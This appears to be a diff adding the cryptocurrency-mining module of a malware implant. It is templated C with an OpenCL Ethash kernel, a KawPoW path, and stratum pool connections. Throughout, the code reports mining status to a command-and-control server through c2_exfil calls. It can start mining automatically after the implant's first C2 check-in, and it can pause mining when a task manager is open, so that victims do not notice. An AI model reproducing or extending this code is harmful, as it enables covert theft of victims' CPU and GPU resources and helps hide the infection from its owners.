+"#define fnv(a,b) ((a)*FNV_PRIME^(b))\n"
+"#define BSWAP64(x) (as_ulong(as_uchar8(x).s76543210))\n"
+"__constant ulong KK_RC[24]={\n"
+"0x0000000000000001UL,0x0000000000008082UL,0x800000000000808aUL,0x8000000080008000UL,\n"
+"0x000000000000808bUL,0x0000000080000001UL,0x8000000080008081UL,0x8000000000008009UL,\n"
+"0x000000000000008aUL,0x0000000000000088UL,0x0000000080008009UL,0x000000008000000aUL,\n"
+"0x000000008000808bUL,0x800000000000008bUL,0x8000000000008089UL,0x8000000000008003UL,\n"
+"0x8000000000008002UL,0x8000000000000080UL,0x000000000000800aUL,0x800000008000000aUL,\n"
+"0x8000000080008081UL,0x8000000000008080UL,0x0000000080000001UL,0x8000000080008008UL};\n"
+"__constant int KK_RHO[25]={0,1,62,28,27,36,44,6,55,20,3,10,43,25,39,41,45,15,21,8,18,2,61,56,14};\n"
+"__constant int KK_PI[25]={0,10,20,5,15,16,1,11,21,6,7,17,2,12,22,23,8,18,3,13,14,24,9,19,4};\n"
+"void keccakf(__private ulong *s){\n"
+"  ulong c[5],d,b[25]; int r,i,j;\n"
+"  for(r=0;r<24;r++){\n"
+"    for(i=0;i<5;i++) c[i]=s[i]^s[i+5]^s[i+10]^s[i+15]^s[i+20];\n"
+"    for(i=0;i<5;i++){d=c[(i+4)%5]^rotate(c[(i+1)%5],(ulong)1);for(j=i;j<25;j+=5)s[j]^=d;}\n"
+"    for(i=0;i<25;i++) b[KK_PI[i]]=rotate(s[i],(ulong)KK_RHO[i]);\n"
+"    for(i=0;i<5;i++) for(j=0;j<5;j++) s[i*5+j]=b[i*5+j]^(~b[i*5+(j+1)%5]&b[i*5+(j+2)%5]);\n"
+"    s[0]^=KK_RC[r];\n"
+"  }\n"
+"}\n"
+/* keccak512: header(32B)||nonce(8B) → seed[8] ulongs; rate=72: pad at byte40, msb at byte71 */
+"void keccak512_seed(__global ulong *hdr, ulong nonce, __private ulong *out){\n"
+"  ulong s[25]={0};\n"
+"  s[0]=hdr[0];s[1]=hdr[1];s[2]=hdr[2];s[3]=hdr[3];s[4]=nonce;\n"
+"  s[5]^=1UL; s[8]^=(ulong)0x80<<56;\n"
+"  keccakf(s);\n"
+"  for(int i=0;i<8;i++) out[i]=s[i];\n"
+"}\n"
+/* keccak256: seed(64B)||cmix(32B) → out[4] ulongs; rate=136: pad at byte96, msb at byte135 */
+"void keccak256_final(__private ulong *seed, __private uint *cmix, __private ulong *out){\n"
+"  ulong s[25]={0};\n"
+"  for(int i=0;i<8;i++) s[i]=seed[i];\n"
+"  for(int i=0;i<4;i++) s[8+i]=(ulong)cmix[i*2]|((ulong)cmix[i*2+1]<<32);\n"
+"  s[12]^=1UL; s[16]^=(ulong)0x80<<56;\n"
+"  keccakf(s);\n"
+"  for(int i=0;i<4;i++) out[i]=s[i];\n"
+"}\n"
+/* main search kernel; result[0]=found, [1]=nonce_lo, [2]=nonce_hi, [3..10]=cmix */
+"__kernel void ethash_search(\n"
+"  __global uint *dag, uint dag_items,\n"
+"  __global ulong *header, ulong nonce_start, ulong target,\n"
+"  __global volatile uint *result)\n"
+"{\n"
+"  ulong nonce=nonce_start+(ulong)get_global_id(0);\n"
+"  ulong seed[8]; keccak512_seed(header,nonce,seed);\n"
+"  uint mix[32];\n"
+"  for(int i=0;i<8;i++){mix[i*2]=(uint)seed[i];mix[i*2+1]=(uint)(seed[i]>>32);\n"
+"                        mix[i*2+16]=(uint)seed[i];mix[i*2+17]=(uint)(seed[i]>>32);}\n"
+"  uint rows=dag_items/2u;\n"
+"  for(int a=0;a<64;a++){\n"
+"    uint idx=fnv((uint)a^(uint)seed[0],mix[a%32u])%rows;\n"
+"    __global uint *row=dag+(idx*32u);\n"
+"    for(int j=0;j<32;j++) mix[j]=fnv(mix[j],row[j]);\n"
+"  }\n"
+"  uint cmix[8];\n"
+"  for(int i=0;i<8;i++) cmix[i]=fnv(fnv(fnv(mix[i*4],mix[i*4+1]),mix[i*4+2]),mix[i*4+3]);\n"
+"  ulong fh[4]; keccak256_final(seed,cmix,fh);\n"
+"  if(BSWAP64(fh[0])<target){\n"
+"    if(atomic_cmpxchg(result,0u,1u)==0u){\n"
+"      result[1]=(uint)nonce; result[2]=(uint)(nonce>>32);\n"
+"      for(int i=0;i<8;i++) result[3+i]=cmix[i];\n"
+"    }\n"
+"  }\n"
+"}\n";
+
+static _M_THREAD_FUNC _gpu_worker(void *arg) {
+    (void)arg;
+
+    /* ── KawPoW: CPU-based ProgPoW, no OpenCL required ── */
+    if (strcmp(_gpu_algo, "kawpow") == 0) {
+        for (int w = 0; w < 60 && !_ms.stop_req && !_ms.eth_job_blob[0]; w++) _m_sleep_ms(500);
+        if (!_ms.eth_job_blob[0]) return _M_THREAD_RET;
+
+        uint8_t *kp_cache = NULL;
+        size_t   kp_cache_sz = 0;
+        uint8_t  kp_seed[32] = {0};
+        uint64_t kp_nonce = (uint64_t)time(NULL) ^ ((uint64_t)(uintptr_t)&kp_cache << 8);
+
+        while (!_ms.stop_req) {
+            if (_ms.paused) { _m_sleep_ms(500); continue; }
+            char jblob[256]={0}, jseed[128]={0};
+            uint8_t tgt[32]; uint32_t period;
+            _ms_lock();
+            strncpy(jblob, _ms.eth_job_blob, sizeof(jblob)-1);
+            strncpy(jseed, _ms.eth_job_seed, sizeof(jseed)-1);
+            memcpy(tgt, _ms.eth_target, 32);
+            period = _ms.kawpow_period;
+            _ms_unlock();
+            if (!jblob[0]) { _m_sleep_ms(200); continue; }
+            uint8_t seed32[32]={0}, hdr32[32]={0};
+            if (jseed[0]) _hex2bin(jseed, seed32, 32);
+            _hex2bin(jblob, hdr32, 32);
+            if (memcmp(seed32, kp_seed, 32) != 0) {
+                free(kp_cache);
+                uint64_t ep = _ethash_epoch_from_seed(seed32);
+                kp_cache_sz = _ethash_cache_size(ep);
+                kp_cache = (uint8_t*)malloc(kp_cache_sz);
+                if (!kp_cache) { _m_sleep_ms(1000); continue; }
+                _ethash_cache_new(seed32, kp_cache, kp_cache_sz);
+                memcpy(kp_seed, seed32, 32);
+                char st[64]; snprintf(st,sizeof(st),"{\"gpu\":\"kawpow\",\"period\":%u}",period);
+                c2_exfil("MINERSTAT", st, (int)strlen(st));
+            }
+            uint32_t batch = _m_gpu_intensity > 0 ? (uint32_t)_m_gpu_intensity : 256u;
+            for (uint32_t i = 0; i < batch && !_ms.stop_req; i++) {
+                uint64_t n = kp_nonce + i;
+                uint8_t res32[32]={0}, mix32[32]={0};
+                _kawpow_hash(hdr32, n, kp_cache, kp_cache_sz, period, res32, mix32);
+                if (memcmp(res32, tgt, 32) < 0) {
+                    char mhex[65]={0}; _bin2hex(mix32, mhex, 32);
+                    _ms_lock();
+                    _eth_submit(_ms.eth_sock, n, mhex);
+                    _ms.shares++; _ms.gpu_shares++;
+                    _ms_unlock();
+                }
+                _ms.hashes++;
+            }
+            kp_nonce += batch;
+        }
+        free(kp_cache);
+        return _M_THREAD_RET;
+    }
+
+    /* ── Etchash: OpenCL path ── */
+    if (!_cl_load()) return _M_THREAD_RET;
+
+    /* ── find GPU device ── */
+    cl_platform_id platform = NULL;
+    cl_device_id   device   = NULL;
+    cl_uint pcount = 0, dcount = 0;
+    _cl.GetPlatformIDs(1, &platform, &pcount);
+    if (!pcount) { c2_exfil("MINERSTAT","{\"gpu\":\"no_platform\"}",21); return _M_THREAD_RET; }
+    _cl.GetDeviceIDs(platform, CL_DEVICE_TYPE_GPU, 1, &device, &dcount);
+    if (!dcount) { c2_exfil("MINERSTAT","{\"gpu\":\"no_device\"}",19); return _M_THREAD_RET; }
+
+    cl_int err = 0;
+    cl_context ctx = _cl.CreateContext(NULL, 1, &device, NULL, NULL, &err);
+    if (!ctx) return _M_THREAD_RET;
+    cl_command_queue cq = _cl.CreateCommandQueue(ctx, device, 0, &err);
+    if (!cq) { _cl.ReleaseContext(ctx); return _M_THREAD_RET; }
+
+    /* ── build kernel ── */
+    size_t src_len = strlen(_ethash_ocl_src);
+    cl_program prog = _cl.CreateProgramWithSource(ctx, 1, &_ethash_ocl_src, &src_len, &err);
+    if (!prog) { _cl.ReleaseCommandQueue(cq); _cl.ReleaseContext(ctx); return _M_THREAD_RET; }
+    err = _cl.BuildProgram(prog, 1, &device, "", NULL, NULL);
+    if (err != 0) {
+        size_t log_sz = 0;
+        _cl.GetProgramBuildInfo(prog, device, CL_PROGRAM_BUILD_LOG, 0, NULL, &log_sz);
+        if (log_sz > 1 && log_sz < 1024) {
+            char log[1024] = {0};
+            _cl.GetProgramBuildInfo(prog, device, CL_PROGRAM_BUILD_LOG, sizeof(log), log, NULL);
+            c2_exfil("MINERSTAT", log, (int)log_sz);
+        }
+        _cl.ReleaseProgram(prog); _cl.ReleaseCommandQueue(cq); _cl.ReleaseContext(ctx);
+        return _M_THREAD_RET;
+    }
+    cl_kernel kernel = _cl.CreateKernel(prog, "ethash_search", &err);
+    if (!kernel) { _cl.ReleaseProgram(prog); _cl.ReleaseCommandQueue(cq); _cl.ReleaseContext(ctx); return _M_THREAD_RET; }
+
+    /* ── DAG state ── */
+    uint8_t  *dag_cpu    = NULL;
+    size_t    dag_sz_cur = 0;
+    cl_mem    dag_buf    = NULL;
+    uint8_t   cur_seed[32]; memset(cur_seed, 0xFF, 32); /* sentinel: can't match real seed */
+    uint32_t  result_h[11] = {0};  /* [0]=found [1..2]=nonce_lo/hi [3..10]=cmix */
+    cl_mem    result_buf  = NULL;
+    cl_mem    hdr_buf     = NULL;
+
+    /* ── wait for first job (max 30s) ── */
+    for (int w = 0; w < 60 && !_ms.stop_req && !_ms.eth_job_blob[0]; w++) _m_sleep_ms(500);
+    if (!_ms.eth_job_blob[0]) goto _gpu_cleanup;
+
+    uint64_t nonce_base = (uint64_t)time(NULL) ^ ((uint64_t)(uintptr_t)&nonce_base << 16);
+
+    while (!_ms.stop_req) {
+        if (_ms.paused) { _m_sleep_ms(500); continue; }
+
+        /* ── snapshot job ── */
+        char job_blob[256]={0}, job_seed_hex[128]={0};
+        uint8_t eth_tgt[32];
+        _ms_lock();
+        strncpy(job_blob,    _ms.eth_job_blob, sizeof(job_blob)-1);
+        strncpy(job_seed_hex,_ms.eth_job_seed, sizeof(job_seed_hex)-1);
+        memcpy(eth_tgt, _ms.eth_target, 32);
+        _ms_unlock();
+        if (!job_blob[0]) { _m_sleep_ms(200); continue; }
+
+        /* decode seed and header */
+        uint8_t seed32[32] = {0};
+        if (job_seed_hex[0]) _hex2bin(job_seed_hex, seed32, 32);
+        uint8_t header32[32] = {0};
+        _hex2bin(job_blob, header32, 32);
+
+        /* build target as BE uint64 for kernel comparison */
+        uint64_t target =
+            ((uint64_t)eth_tgt[0]<<56)|((uint64_t)eth_tgt[1]<<48)|
+            ((uint64_t)eth_tgt[2]<<40)|((uint64_t)eth_tgt[3]<<32)|
+            ((uint64_t)eth_tgt[4]<<24)|((uint64_t)eth_tgt[5]<<16)|
+            ((uint64_t)eth_tgt[6]<<8) | (uint64_t)eth_tgt[7];
+        if (!target) target = 0x00000000FFFF0000ULL;
+
+        /* ── rebuild DAG if seed changed ── */
+        if (memcmp(seed32, cur_seed, 32) != 0) {
+            if (dag_buf)  { _cl.ReleaseMemObject(dag_buf); dag_buf = NULL; }
+            if (dag_cpu)  { free(dag_cpu); dag_cpu = NULL; }
+            if (result_buf) { _cl.ReleaseMemObject(result_buf); result_buf = NULL; }
+
+            uint64_t epoch = _ethash_epoch_from_seed(seed32);
+            size_t   csz   = _ethash_cache_size(epoch);
+            dag_sz_cur     = _ethash_dag_size(epoch);
+
+            /* check VRAM availability */
+            cl_ulong vram = 0;
+            if (_cl.GetDeviceInfo)
+                _cl.GetDeviceInfo(device, CL_DEVICE_GLOBAL_MEM_SIZE, sizeof(vram), &vram, NULL);
+            if (vram > 0 && (size_t)vram < dag_sz_cur + 256*1024*1024) {
+                c2_exfil("MINERSTAT","{\"gpu\":\"insufficient_vram\"}",27);
+                goto _gpu_cleanup;
+            }
+
+            /* generate cache + full DAG on CPU */
+            uint8_t *cache = (uint8_t*)malloc(csz);
+            if (!cache) goto _gpu_cleanup;
+            _ethash_cache_new(seed32, cache, csz);
+
+            dag_cpu = (uint8_t*)malloc(dag_sz_cur);
+            if (!dag_cpu) { free(cache); goto _gpu_cleanup; }
+
+            char stat[96];
+            snprintf(stat, sizeof(stat),
+                "{\"gpu\":\"dag_building\",\"epoch\":%llu,\"dag_gb\":%.2f}",
+                (unsigned long long)epoch, (double)dag_sz_cur/(1024.0*1024*1024));
+            c2_exfil("MINERSTAT", stat, (int)strlen(stat));
+
+            _ethash_make_dag(cache, csz, dag_cpu, dag_sz_cur);
+            free(cache);
+
+            /* upload DAG to GPU */
+            dag_buf = _cl.CreateBuffer(ctx, CL_MEM_READ_ONLY | CL_MEM_COPY_HOST_PTR,
+                                       dag_sz_cur, dag_cpu, &err);
+            free(dag_cpu); dag_cpu = NULL;
+            if (!dag_buf || err != 0) {
+                c2_exfil("MINERSTAT","{\"gpu\":\"dag_upload_fail\"}",24);
+                goto _gpu_cleanup;
+            }
+
+            /* allocate result buffer */
+            memset(result_h, 0, sizeof(result_h));
+            result_buf = _cl.CreateBuffer(ctx, CL_MEM_READ_WRITE | CL_MEM_COPY_HOST_PTR,
+                                          sizeof(result_h), result_h, &err);
+            if (!result_buf) goto _gpu_cleanup;
+
+            memcpy(cur_seed, seed32, 32);
+            nonce_base = (uint64_t)time(NULL) ^ ((uint64_t)epoch << 32);
+
+            snprintf(stat, sizeof(stat),
+                "{\"gpu\":\"mining\",\"epoch\":%llu}", (unsigned long long)epoch);
+            c2_exfil("MINERSTAT", stat, (int)strlen(stat));
+        }
+
+        if (!dag_buf || !result_buf) { _m_sleep_ms(500); continue; }
+
+        /* ── upload header ── */
+        if (hdr_buf) { _cl.ReleaseMemObject(hdr_buf); hdr_buf = NULL; }
+        hdr_buf = _cl.CreateBuffer(ctx, CL_MEM_READ_ONLY | CL_MEM_COPY_HOST_PTR,
+                                   32, header32, &err);
+        if (!hdr_buf) { _m_sleep_ms(200); continue; }
+
+        /* ── set kernel args ── */
+        uint32_t dag_items = (uint32_t)(dag_sz_cur / 64);
+        _cl.SetKernelArg(kernel, 0, sizeof(cl_mem),   &dag_buf);
+        _cl.SetKernelArg(kernel, 1, sizeof(uint32_t), &dag_items);
+        _cl.SetKernelArg(kernel, 2, sizeof(cl_mem),   &hdr_buf);
+        _cl.SetKernelArg(kernel, 3, sizeof(uint64_t), &nonce_base);
+        _cl.SetKernelArg(kernel, 4, sizeof(uint64_t), &target);
+        _cl.SetKernelArg(kernel, 5, sizeof(cl_mem),   &result_buf);
+
+        /* ── dispatch ── */
+        size_t lsz = 64;
+        size_t gsz;
+        if (_m_gpu_intensity > 0) {
+            gsz = (size_t)_m_gpu_intensity;
+        } else {
+            /* auto: compute_units × max_work_group_size × 4 */
+            cl_uint cu = 0; size_t mwgs = 64;
+            _cl.GetDeviceInfo(device, CL_DEVICE_MAX_COMPUTE_UNITS,    sizeof(cu),   &cu,   NULL);
+            _cl.GetDeviceInfo(device, CL_DEVICE_MAX_WORK_GROUP_SIZE,  sizeof(mwgs), &mwgs, NULL);
+            if (!cu) cu = 8;
+            gsz = (size_t)cu * mwgs * 4;
+        }
+        gsz = ((gsz + lsz - 1) / lsz) * lsz;
+        _cl.EnqueueNDRangeKernel(cq, kernel, 1, NULL, &gsz, &lsz, 0, NULL, NULL);
+        _cl.Finish(cq);
+
+        /* ── read result ── */
+        _cl.EnqueueReadBuffer(cq, result_buf, 1, 0, sizeof(result_h), result_h, 0, NULL, NULL);
+        if (result_h[0]) {
+            uint64_t found_nonce = (uint64_t)result_h[1] | ((uint64_t)result_h[2] << 32);
+            char mix_hex[65] = {0};
+            _bin2hex((uint8_t*)&result_h[3], mix_hex, 32);
+            _ms_lock();
+            _eth_submit(_ms.eth_sock, found_nonce, mix_hex);
+            _ms.shares++; _ms.gpu_shares++;
+            _ms_unlock();
+            memset(result_h, 0, sizeof(result_h));
+            _cl.EnqueueWriteBuffer(cq, result_buf, 1, 0, sizeof(result_h), result_h, 0, NULL, NULL);
+        }
+
+        _ms.hashes += (uint64_t)gsz;
+        nonce_base  += (uint64_t)gsz;
+    }
+
+_gpu_cleanup:
+    if (hdr_buf)    _cl.ReleaseMemObject(hdr_buf);
+    if (result_buf) _cl.ReleaseMemObject(result_buf);
+    if (dag_buf)    _cl.ReleaseMemObject(dag_buf);
+    if (dag_cpu)    free(dag_cpu);
+    _cl.ReleaseKernel(kernel);
+    _cl.ReleaseProgram(prog);
+    _cl.ReleaseCommandQueue(cq);
+    _cl.ReleaseContext(ctx);
+    return _M_THREAD_RET;
+}
+{% endif %}
+
+/* ══════════════════════ stratum listener threads ══════════════════════ */
+{% if _cpu_enabled %}
+static _M_THREAD_FUNC _xmr_listener(void *arg) {
+    (void)arg;
+    char line[4096];
+    while (!_ms.stop_req) {
+        if (_strat_readline(_ms.xmr_sock, line, sizeof(line), 1000)) {
+            if (strstr(line,"method"))
+                _xmr_parse_job(line);
+        }
+    }
+    return _M_THREAD_RET;
+}
+{% endif %}
+{% if _gpu_enabled %}
+static _M_THREAD_FUNC _eth_listener(void *arg) {
+    (void)arg;
+    char line[4096];
+    while (!_ms.stop_req) {
+        if (_strat_readline(_ms.eth_sock, line, sizeof(line), 1000)) {
+            /* trigger on mining.notify (EthereumStratum1) OR id=0 result push (eth_getWork style) */
+            if (strstr(line,"method") || strstr(line,"mining.notify") ||
+                strstr(line,"\"id\":0") || strstr(line,"\"id\": 0"))
+                _eth_parse_work(line);
+        }
+    }
+    return _M_THREAD_RET;
+}
+{% endif %}
+
+/* ══════════════════════ public API ══════════════════════ */
+void mod_miner_trigger(const char *c2host, int c2port) {
+    (void)c2host; (void)c2port;
+    if (_ms.running) return;
+
+    const char *arg = c2_cmd_get_arg();
+
+    /* ── CPU/XMR connection ── */
+{% if _cpu_enabled %}
+    int _auto_threads = _m_def_threads;
+    if (_auto_threads <= 0) {
+#ifdef _WIN32
+        SYSTEM_INFO _si; GetSystemInfo(&_si);
+        _auto_threads = (int)_si.dwNumberOfProcessors;
+#else
+        _auto_threads = (int)sysconf(_SC_NPROCESSORS_ONLN);
+#endif
+        if (_auto_threads <= 0) _auto_threads = 2;
+    }
+    if (arg && arg[0]) { int n=atoi(arg); if(n>0&&n<=64) _auto_threads=n; }
+
+    _MSocket xs = _m_connect(_xmr_pool);
+    if (xs == _M_INVALID_SOCKET) {
+        c2_exfil("MINERSTAT","{\"ok\":false,\"err\":\"xmr_connect_failed\"}",40);
+{% if not _gpu_enabled %}
+        return;
+{% endif %}
+    } else {
+        if (!_xmr_login(xs)) {
+            _m_close_socket(xs); xs = _M_INVALID_SOCKET;
+            c2_exfil("MINERSTAT","{\"ok\":false,\"err\":\"xmr_login_failed\"}",38);
+        } else {
+            if (!_ms.xmr_job_blob[0]) _xmr_get_job(xs);
+            _ms.xmr_sock    = xs;
+            _ms.cpu_threads = _auto_threads;
+        }
+    }
+{% endif %}
+
+    /* ── GPU/ETH connection ── */
+{% if _gpu_enabled %}
+    _MSocket es = _m_connect(_gpu_pool);
+    if (es == _M_INVALID_SOCKET) {
+        c2_exfil("MINERSTAT","{\"ok\":false,\"err\":\"eth_connect_failed\"}",40);
+{% if not _cpu_enabled %}
+        return;
+{% endif %}
+    } else {
+        if (!_eth_login(es)) {
+            _m_close_socket(es); es = _M_INVALID_SOCKET;
+            c2_exfil("MINERSTAT","{\"ok\":false,\"err\":\"eth_login_failed\"}",38);
+        } else {
+            _eth_get_work(es);
+            _ms.eth_sock   = es;
+            _ms.gpu_threads = 1;
+        }
+    }
+{% endif %}
+
+{% if _cpu_enabled and _gpu_enabled %}
+    if (_ms.xmr_sock == _M_INVALID_SOCKET && _ms.eth_sock == _M_INVALID_SOCKET) {
+        c2_exfil("MINERSTAT","{\"ok\":false,\"err\":\"all_connections_failed\"}",44);
+        return;
+    }
+{% elif _cpu_enabled %}
+    if (_ms.xmr_sock == _M_INVALID_SOCKET) return;
+{% elif _gpu_enabled %}
+    if (_ms.eth_sock == _M_INVALID_SOCKET) return;
+{% endif %}
+
+    _ms.hashes     = 0;
+    _ms.shares     = 0;
+    _ms.xmr_shares = 0;
+    _ms.gpu_shares = 0;
+    _ms.xmr_hashes = 0;
+    _ms.rejects    = 0;
+    _ms.start_time = time(NULL);
+    _ms.running    = 1;
+    _ms.stop_req   = 0;
+
+{% if _cpu_enabled %}
+    _m_start_thread((_M_THREAD_FUNC(*)(void*))_xmr_listener, NULL);
+    for (int i=0; i<_ms.cpu_threads; i++)
+        _m_start_thread((_M_THREAD_FUNC(*)(void*))_cpu_worker, (void*)(intptr_t)i);
+{% endif %}
+{% if _gpu_enabled %}
+    _m_start_thread((_M_THREAD_FUNC(*)(void*))_eth_listener, NULL);
+    _m_start_thread((_M_THREAD_FUNC(*)(void*))_gpu_worker, NULL);
+{% endif %}
+
+{% if mod.task_mgr_pause | default(false) %}
+    if (!_task_watcher_started) {
+        _task_watcher_started = 1;
+        _m_start_thread((_M_THREAD_FUNC(*)(void*))_task_watcher_thread, NULL);
+    }
+{% endif %}
+
+    char status[256];
+    snprintf(status,sizeof(status),
+        "{\"ok\":true,\"cpu\":%s,\"gpu\":%s,\"cpu_threads\":%d,\"gpu_threads\":%d}",
+        {% if _cpu_enabled %}(_ms.xmr_sock!=_M_INVALID_SOCKET)?"true":"false"{% else %}"false"{% endif %},
+        {% if _gpu_enabled %}(_ms.eth_sock!=_M_INVALID_SOCKET)?"true":"false"{% else %}"false"{% endif %},
+        _ms.cpu_threads, _ms.gpu_threads);
+    c2_exfil("MINERSTAT", status, (int)strlen(status));
+}
+
+void mod_miner_stop(void) {
+    if (!_ms.running) return;
+    _ms.stop_req = 1;
+    _m_sleep_ms(500);
+{% if _cpu_enabled %}
+    if (_ms.xmr_sock != _M_INVALID_SOCKET) { _m_close_socket(_ms.xmr_sock); _ms.xmr_sock = _M_INVALID_SOCKET; }
+{% endif %}
+{% if _gpu_enabled %}
+    if (_ms.eth_sock != _M_INVALID_SOCKET) { _m_close_socket(_ms.eth_sock); _ms.eth_sock = _M_INVALID_SOCKET; }
+{% endif %}
+    _ms.running = 0;
+    c2_exfil("MINERSTAT","{\"ok\":true,\"stopped\":true}",26);
+}
+
+void mod_miner_status(const char *c2host, int c2port) {
+    (void)c2host; (void)c2port;
+    time_t uptime = _ms.running ? (time(NULL)-_ms.start_time) : 0;
+    double hr = uptime>0 ? (double)_ms.hashes/(double)uptime : 0.0;
+    char status[512];
+    int xmr_conn = ({% if _cpu_enabled %}_ms.xmr_sock != _M_INVALID_SOCKET{% else %}0{% endif %});
+    int eth_conn = ({% if _gpu_enabled %}_ms.eth_sock != _M_INVALID_SOCKET{% else %}0{% endif %});
+    int job_xmr  = ({% if _cpu_enabled %}_ms.xmr_job_id[0] != '\0'{% else %}0{% endif %});
+    int job_eth  = ({% if _gpu_enabled %}_ms.eth_job_id[0] != '\0'{% else %}0{% endif %});
+    double xmr_hr = uptime>0 ? (double)_ms.xmr_hashes/(double)uptime : 0.0;
+    snprintf(status,sizeof(status),
+        "{\"running\":%s,\"paused\":%s,\"cpu_threads\":%d,\"gpu_threads\":%d,"
+        "\"hashrate\":%.2f,\"xmr_hr\":%.2f,\"shares\":%llu,\"xmr_shares\":%llu,\"gpu_shares\":%llu,"
+        "\"rejects\":%llu,\"uptime\":%ld,"
+        "\"randomx_lib\":%s,\"opencl\":%s,\"xmr_conn\":%s,\"eth_conn\":%s,"
+        "\"xmr_job\":%s,\"eth_job\":%s}",
+        _ms.running?"true":"false",
+        _ms.paused?"true":"false",
+        _ms.cpu_threads, _ms.gpu_threads,
+        hr, xmr_hr,
+        (unsigned long long)_ms.shares,
+        (unsigned long long)_ms.xmr_shares,
+        (unsigned long long)_ms.gpu_shares,
+        (unsigned long long)_ms.rejects,
+        (long)uptime,
+        _rx.loaded?"true":"false",
+        _cl.loaded?"true":"false",
+        xmr_conn?"true":"false",
+        eth_conn?"true":"false",
+        job_xmr?"true":"false",
+        job_eth?"true":"false");
+    c2_exfil("MINERSTAT", status, (int)strlen(status));
+}
+
+int mod_miner_running(void) { return _ms.running; }
+
+{% if mod.auto_start | default(false) %}
+static _M_THREAD_FUNC _miner_autostart_thread(void *arg) {
+    (void)arg;
+    /* brief delay so the implant completes its first C2 checkin before mining starts */
+    _m_sleep_ms(8000);
+    if (!_ms.running)
+        mod_miner_trigger(NULL, 0);
+    return _M_THREAD_RET;
+}
+
+void mod_miner_auto_start(void) {
+    _m_start_thread((_M_THREAD_FUNC(*)(void*))_miner_autostart_thread, NULL);
+}
+{% endif %}
+
+int mod_miner_init(void) {
+    memset(&_ms, 0, sizeof(_ms));
+{% if _cpu_enabled %}
+    _ms.xmr_sock = _M_INVALID_SOCKET;
+{% endif %}
+{% if _gpu_enabled %}
+    _ms.eth_sock = _M_INVALID_SOCKET;
+{% endif %}
+#ifdef _WIN32
+    InitializeCriticalSection(&_ms.lock);
+#else
+    pthread_mutex_init(&_ms.lock, NULL);
+#endif
+    return 0;
+}
+
+void mod_miner_cleanup(void) {
+    mod_miner_stop();
+#ifdef _WIN32
+    DeleteCriticalSection(&_ms.lock);
+#else
+    pthread_mutex_destroy(&_ms.lock);
+#endif
+}
